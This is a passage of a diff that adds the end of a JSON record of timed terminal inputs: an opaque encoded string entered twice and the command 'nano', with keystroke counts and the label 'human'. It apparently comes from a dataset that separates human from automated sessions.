+  {
+   "index": 110,
+   "text": "N/jFdUnWSkA2wEgzupDZmPU6jyJ/BosOxJVkih4oQB1s9BO+HzI7oA5sDfO/gw1R",
+   "t_start": 4290.590000152588,
+   "t_enter": 4290.590000152588,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 111,
+   "text": "N/jFdUnWSkA2wEgzupDZmPU6jyJ/BosOxJVkih4oQB1s9BO+HzI7oA5sDfO/gw1R",
+   "t_start": 4290.647000074387,
+   "t_enter": 4290.647000074387,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 112,
+   "text": "nano",
+   "t_start": 4336.861000061035,
+   "t_enter": 4336.861000061035,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "human"
+}
